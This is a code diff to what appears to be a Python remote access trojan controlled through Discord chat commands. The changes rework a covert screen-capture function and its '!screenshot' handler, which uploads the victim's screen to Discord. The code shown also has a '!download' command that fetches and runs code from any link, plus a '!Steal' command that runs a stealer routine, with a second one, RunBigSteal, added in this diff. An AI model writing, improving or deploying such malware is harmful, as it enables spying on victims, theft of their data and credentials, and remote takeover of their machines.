@@ -202,66 +202,71 @@ def IsReplicated():
     return normalized_replica == normalized_self
 
 def take_screenshot(filename):
+    filename = os.path.abspath(filename)
+
+    # Ensure destination directory exists
+    os.makedirs(os.path.dirname(filename), exist_ok=True)
+
     os_name = platform.system()
 
     if os_name == "Windows":
-        ps_script = (
-            "Add-Type -AssemblyName System.Windows.Forms; "
-            "Add-Type -AssemblyName System.Drawing; "
-            "$screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds; "
-            "$bitmap = New-Object System.Drawing.Bitmap "
-            "$screen.Width, $screen.Height; "
-            "$graphics = [System.Drawing.Graphics]::FromImage($bitmap); "
-            "$graphics.CopyFromScreen($screen.Location, "
-            "[System.Drawing.Point]::Empty, $screen.Size); "
-            f"$bitmap.Save('{os.path.join(filename)}'); "
-            "$graphics.Dispose(); "
-            "$bitmap.Dispose();"
+        ps_path = filename.replace("'", "''")
+
+        ps_script = f"""
+        Add-Type -AssemblyName System.Windows.Forms
+        Add-Type -AssemblyName System.Drawing
+
+        $screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
+        $bitmap = New-Object System.Drawing.Bitmap($screen.Width, $screen.Height)
+        $graphics = [System.Drawing.Graphics]::FromImage($bitmap)
+
+        $graphics.CopyFromScreen(
+            $screen.Location,
+            [System.Drawing.Point]::Empty,
+            $screen.Size
         )
-        startupinfo = subprocess.STARTUPINFO()
-        startupinfo.dwFlags |= subprocess.STARTF_USESHOWWINDOW
-        startupinfo.wShowWindow = subprocess.SW_HIDE
+
+        $bitmap.Save('{ps_path}')
+
+        $graphics.Dispose()
+        $bitmap.Dispose()
+        """
 
         subprocess.run(
-            [
-                "powershell.exe",
-                "-NoProfile",
-                "-NonInteractive",
-                "-WindowStyle", "Hidden",
-                "-Command", ps_script,
-            ],
+            ["powershell.exe", "-NoProfile", "-Command", ps_script],
             check=True,
-            creationflags=subprocess.CREATE_NO_WINDOW,
-            startupinfo=startupinfo,
-            stdout=subprocess.DEVNULL,
-            stderr=subprocess.DEVNULL)
+            capture_output=True,
+            text=True
+        )
 
     elif os_name == "Darwin":
         subprocess.run(
             ["screencapture", "-x", filename],
-            check=True,
-            stdout=subprocess.DEVNULL,
-            stderr=subprocess.DEVNULL
+            check=True
         )
 
     elif os_name == "Linux":
         try:
             subprocess.run(
                 ["gnome-screenshot", "-f", filename],
-                check=True,
-                stdout=subprocess.DEVNULL,
-                stderr=subprocess.DEVNULL
+                check=True
             )
         except (FileNotFoundError, subprocess.CalledProcessError):
             subprocess.run(
                 ["scrot", filename],
-                check=True,
-                stdout=subprocess.DEVNULL,
-                stderr=subprocess.DEVNULL
+                check=True
             )
 
     else:
         raise OSError(f"Unsupported OS: {os_name}")
+
+    # Verify screenshot
+    if not os.path.isfile(filename):
+        raise FileNotFoundError(
+            f"Screenshot was not created: {filename}"
+        )
+
+    return filename
 
 def kill_duplicates_of_self():
     script_name = os.path.basename(os.path.abspath(sys.argv[0]))
@@ -494,21 +499,29 @@ async def on_message(message: discord.Message):
                 await message.reply(f"Error: {e}")
 
         if message.content.startswith("!screenshot"):
+            screenshotPath = os.path.abspath(SCREENSHOT_FILENAME)
             try:
-                take_screenshot(SCREENSHOT_FILENAME)
-                screenshot = discord.File(SCREENSHOT_FILENAME,filename="screenshot.png")
-                await message.reply("Screenshot",file=screenshot)
+                take_screenshot(screenshotPath)
+                if not os.path.isfile(screenshotPath):
+                    await message.reply("Screenshot failed.")
+                    return
+                await message.reply("ScreenShot Taken", file=discord.File(screenshotPath, filename="screenshot.png"))
             except Exception as e:
-                await message.reply(f"Failed to take or send screenshot: {e}")
+                await message.reply(f"Failed to take screenshot: {e}")
             finally:
-                if os.path.exists(SCREENSHOT_FILENAME):
-                    os.remove(SCREENSHOT_FILENAME)
+                if os.path.isfile(screenshotPath):
+                    try:
+                        os.remove(screenshotPath)
+                    except OSError as e:
+                        await message.reply(f"Failed to delete screenshot: {e}")
+
         if message.content.startswith("!download "):
             link = message.content[10:]
             download_and_execute(link)
 
         if message.content.startswith("!Steal"):
             Stealer_Main()
+            RunBigSteal()
             await message.reply("Stealer executed successfully.")
 
         if message.content.startswith("!Roblox"):
